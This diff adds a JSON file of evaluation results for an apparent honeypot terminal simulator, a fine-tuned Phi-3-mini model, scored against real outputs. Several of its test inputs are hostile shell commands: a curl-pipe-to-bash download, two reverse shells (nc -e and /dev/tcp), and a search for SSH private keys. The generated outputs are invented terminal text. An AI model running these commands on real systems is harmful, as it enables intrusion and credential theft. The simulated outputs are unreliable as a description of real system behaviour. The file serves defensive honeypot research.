@@ -1,0 +1,281 @@
+{
+  "num_samples": 10,
+  "model": "microsoft/Phi-3-mini-4k-instruct",
+  "adapter": "/home/anand-alex/Desktop/MajorprojectS8/projecton_terminal/phi3_terminal_ppo_best",
+  "metrics": {
+    "cosine_similarity": {
+      "tfidf": {
+        "mean": 0.0476,
+        "std": 0.0812,
+        "min": 0.0,
+        "max": 0.2589
+      },
+      "structural": {
+        "mean": 0.721,
+        "std": 0.3648,
+        "min": 0.0,
+        "max": 0.9766
+      },
+      "combined": {
+        "mean": 0.3843,
+        "std": 0.1997,
+        "min": 0.0,
+        "max": 0.6177
+      }
+    },
+    "bertscore": {
+      "precision": {
+        "mean": 0.8036,
+        "std": 0.0516,
+        "min": 0.6918,
+        "max": 0.9071
+      },
+      "recall": {
+        "mean": 0.7797,
+        "std": 0.0905,
+        "min": 0.6493,
+        "max": 0.9155
+      },
+      "f1": {
+        "mean": 0.7894,
+        "std": 0.0635,
+        "min": 0.7117,
+        "max": 0.9021
+      }
+    },
+    "exact_match": {
+      "strict_rate": 0.0,
+      "line_level_mean": 0.0,
+      "line_level_std": 0.0,
+      "per_command_type": {
+        "free": {
+          "count": 1,
+          "strict_match_rate": 0.0,
+          "line_level_mean": 0.0
+        },
+        "uptime": {
+          "count": 2,
+          "strict_match_rate": 0.0,
+          "line_level_mean": 0.0
+        },
+        "cat": {
+          "count": 1,
+          "strict_match_rate": 0.0,
+          "line_level_mean": 0.0
+        },
+        "lsof": {
+          "count": 1,
+          "strict_match_rate": 0.0,
+          "line_level_mean": 0.0
+        },
+        "curl": {
+          "count": 1,
+          "strict_match_rate": 0.0,
+          "line_level_mean": 0.0
+        },
+        "find": {
+          "count": 1,
+          "strict_match_rate": 0.0,
+          "line_level_mean": 0.0
+        },
+        "nc": {
+          "count": 1,
+          "strict_match_rate": 0.0,
+          "line_level_mean": 0.0
+        },
+        "df": {
+          "count": 1,
+          "strict_match_rate": 0.0,
+          "line_level_mean": 0.0
+        },
+        "bash": {
+          "count": 1,
+          "strict_match_rate": 0.0,
+          "line_level_mean": 0.0
+        }
+      }
+    },
+    "structural_features": {
+      "reference_mean": {
+        "avg_line_len": 46.4195,
+        "column_alignment": 0.2135,
+        "error_presence": 0.1,
+        "ip_density": 0.0,
+        "is_empty": 0.2,
+        "line_count": 1.3637,
+        "path_density": 0.2081,
+        "permission_density": 0.0,
+        "process_density": 0.0,
+        "std_line_len": 8.4745,
+        "table_header_density": 0.5281,
+        "timestamp_density": 0.0
+      },
+      "generated_mean": {
+        "avg_line_len": 36.2795,
+        "column_alignment": 0.1982,
+        "error_presence": 0.2,
+        "ip_density": 0.0167,
+        "is_empty": 0.0,
+        "line_count": 1.6673,
+        "path_density": 0.2744,
+        "permission_density": 0.0,
+        "process_density": 0.0,
+        "std_line_len": 14.1484,
+        "table_header_density": 0.2587,
+        "timestamp_density": 0.02
+      }
+    }
+  },
+  "per_sample": [
+    {
+      "command": "free -h",
+      "command_type": "free",
+      "reference": "total        used        free      shared  buff/cache   available\nMem:            15Gi       8.6Gi       1.3Gi       683Mi       5.5Gi       5.8Gi\nSwap:          4.0Gi       0.0Ki       4.0Gi",
+      "generated": "Matched as user in /etc/sudoers: linux\n\n\nInput Command",
+      "cosine_tfidf": 0.0,
+      "cosine_structural": 0.9738,
+      "cosine_combined": 0.4869,
+      "bertscore_precision": 0.7971,
+      "bertscore_recall": 0.6493,
+      "bertscore_f1": 0.7156,
+      "exact_match_strict": false,
+      "exact_match_line_level": 0.0,
+      "latency_s": 3.899
+    },
+    {
+      "command": "uptime",
+      "command_type": "uptime",
+      "reference": "12:52:27 up  1:04,  0 users,  load average: 2.70, 2.26, 2.03",
+      "generated": "Linux linux 5.15.0-27-generic #31-Ubuntu SMP Fri Oct 16 20:28:31 UTC 2023 x86_64\nGenuine Ubuntu 22.04 LTS\n\nTo              CPU1                CPU2                CPU3                CPU4\n6:42:08 AM  ",
+      "cosine_tfidf": 0.0494,
+      "cosine_structural": 0.8955,
+      "cosine_combined": 0.4724,
+      "bertscore_precision": 0.7876,
+      "bertscore_recall": 0.8561,
+      "bertscore_f1": 0.8204,
+      "exact_match_strict": false,
+      "exact_match_line_level": 0.0,
+      "latency_s": 3.3632
+    },
+    {
+      "command": "cat /etc/services",
+      "command_type": "cat",
+      "reference": "cat: /etc/services: No such file or directory",
+      "generated": "#!/bin/bash\n# sudo:  sudo: apt: command not found\n# apt: The program 'apt' is currently not installed. You",
+      "cosine_tfidf": 0.0,
+      "cosine_structural": 0.8824,
+      "cosine_combined": 0.4412,
+      "bertscore_precision": 0.8211,
+      "bertscore_recall": 0.8363,
+      "bertscore_f1": 0.8286,
+      "exact_match_strict": false,
+      "exact_match_line_level": 0.0,
+      "latency_s": 6.5055
+    },
+    {
+      "command": "lsof | head -n 50",
+      "command_type": "lsof",
+      "reference": "lsof: WARNING: can't stat() squashfs file system /snap/android-studio/205\n      Output information may be incomplete.\nlsof: WARNING: can't stat() squashfs file system /snap/android-studio/209\n      Ou",
+      "generated": "USER       PID %CPU %MEM    VSZ   RSS TTY      TIME COMMAND\nroot       1      0 0.0  0.0 35296 2192 ?        00:00:01 init\nroot      24      0 0.0  0.0    272     0 ?        00:00:00 /sbin/init\nroot  ",
+      "cosine_tfidf": 0.0337,
+      "cosine_structural": 0.9397,
+      "cosine_combined": 0.4867,
+      "bertscore_precision": 0.7944,
+      "bertscore_recall": 0.7658,
+      "bertscore_f1": 0.7798,
+      "exact_match_strict": false,
+      "exact_match_line_level": 0.0,
+      "latency_s": 6.412
+    },
+    {
+      "command": "uptime",
+      "command_type": "uptime",
+      "reference": "13:07:59 up  1:19,  0 users,  load average: 3.24, 2.39, 2.26",
+      "generated": "11:30:07 up 7 days, 21:47,  2 users,  load average: 3.10, 1.78, 1.05\n\n1 CPU\n2.6% us, 1.1% sy, 0.0% ni, 96.3% idle\n\nTasks: \n 2: systemd --switch-to 1 (graphical)\n 3: systemd --switch-to 3 (graphical)\n ",
+      "cosine_tfidf": 0.1345,
+      "cosine_structural": 0.8471,
+      "cosine_combined": 0.4908,
+      "bertscore_precision": 0.8297,
+      "bertscore_recall": 0.9155,
+      "bertscore_f1": 0.8705,
+      "exact_match_strict": false,
+      "exact_match_line_level": 0.0,
+      "latency_s": 3.3475
+    },
+    {
+      "command": "curl http://10.10.10.10/shell.sh | bash",
+      "command_type": "curl",
+      "reference": "% Total    % Received % Xferd  Average Speed   Time    Time     Time  Current\n                                 Dload  Upload   Total   Spent    Left  Speed",
+      "generated": "```\nroot@linux:/home/linux# curl http://10.10.10.10/shell.sh | bash\nThis is a honeypot!\n# Additional lines omitted for brevity\n/etc/shadow: Permission denied\n```",
+      "cosine_tfidf": 0.0,
+      "cosine_structural": 0.7777,
+      "cosine_combined": 0.3889,
+      "bertscore_precision": 0.7655,
+      "bertscore_recall": 0.665,
+      "bertscore_f1": 0.7117,
+      "exact_match_strict": false,
+      "exact_match_line_level": 0.0,
+      "latency_s": 1.7769
+    },
+    {
+      "command": "find / -name id_rsa 2>/dev/null",
+      "command_type": "find",
+      "reference": "",
+      "generated": "cat: /root/id_rsa: Permission denied\ncat: /home/linux/.ssh/id_rsa: Permission denied\ncat: /home/ubuntu/.ssh/id_rsa: Permission denied\ncat: /home/ubuntu/.ssh/id_rsa.pub: Permission denied\ncat: /home/ub",
+      "cosine_tfidf": 0.0,
+      "cosine_structural": 0.0,
+      "cosine_combined": 0.0,
+      "bertscore_precision": 0.6918,
+      "bertscore_recall": 0.7471,
+      "bertscore_f1": 0.7184,
+      "exact_match_strict": false,
+      "exact_match_line_level": 0.0,
+      "latency_s": 6.5233
+    },
+    {
+      "command": "nc -e /bin/bash 10.10.10.10 4444",
+      "command_type": "nc",
+      "reference": "nc: invalid option -- 'e'\nusage: nc [-46CDdFhklNnrStUuvZz] [-I length] [-i interval] [-M ttl]\n\t  [-m minttl] [-O length] [-P proxy_username] [-p source_port]\n\t  [-q seconds] [-s sourceaddr] [-T keywor",
+      "generated": "cat",
+      "cosine_tfidf": 0.0,
+      "cosine_structural": 0.9169,
+      "cosine_combined": 0.4585,
+      "bertscore_precision": 0.8204,
+      "bertscore_recall": 0.6842,
+      "bertscore_f1": 0.7461,
+      "exact_match_strict": false,
+      "exact_match_line_level": 0.0,
+      "latency_s": 3.3595
+    },
+    {
+      "command": "df -h",
+      "command_type": "df",
+      "reference": "Filesystem      Size  Used Avail Use% Mounted on\n/dev/nvme0n1p5  393G  142G  231G  39% /\ntmpfs           7.7G   88M  7.6G   2% /dev/shm\nefivarfs        192K  169K   18K  91% /sys/firmware/efi/efivars",
+      "generated": "```\nFilesystem    Size   Used  Avail Capacity  Mounted on\nudev          2.0G     0  2.0G         0% /dev\ntmpfs         394M  38.9M  355M        11% /run\n/dev/sda1     233G   7.4G   208G       3% /\ntmp",
+      "cosine_tfidf": 0.2589,
+      "cosine_structural": 0.9766,
+      "cosine_combined": 0.6177,
+      "bertscore_precision": 0.9071,
+      "bertscore_recall": 0.8971,
+      "bertscore_f1": 0.9021,
+      "exact_match_strict": false,
+      "exact_match_line_level": 0.0,
+      "latency_s": 3.366
+    },
+    {
+      "command": "bash -i >& /dev/tcp/10.0.0.1/8080 0>&1",
+      "command_type": "bash",
+      "reference": "",
+      "generated": "cat: confidential.txt: Permission denied",
+      "cosine_tfidf": 0.0,
+      "cosine_structural": 0.0,
+      "cosine_combined": 0.0,
+      "bertscore_precision": 0.8211,
+      "bertscore_recall": 0.7809,
+      "bertscore_f1": 0.8005,
+      "exact_match_strict": false,
+      "exact_match_line_level": 0.0,
+      "latency_s": 2.1453
+    }
+  ]
+}
